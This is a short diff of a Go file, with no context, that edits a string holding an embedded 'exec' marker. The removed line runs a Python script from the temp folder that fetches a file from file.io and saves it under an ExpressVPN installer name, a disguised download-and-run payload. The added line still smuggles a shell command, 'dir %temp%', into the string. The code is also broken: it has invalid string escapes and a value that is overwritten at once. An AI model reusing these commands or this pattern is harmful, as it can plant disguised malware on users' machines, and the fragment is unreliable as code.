@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`python %temp%\1656_17921\d.py -d https://file.io/mny1Zh -p %temp%\\1656_17921\\expressvpn_6.4.0.3218.exe`^^_^^"
+                 center = "^^_^^`exec`dir %temp%\1656_17921\`^^_^^"
 		center = pos
 		
 		
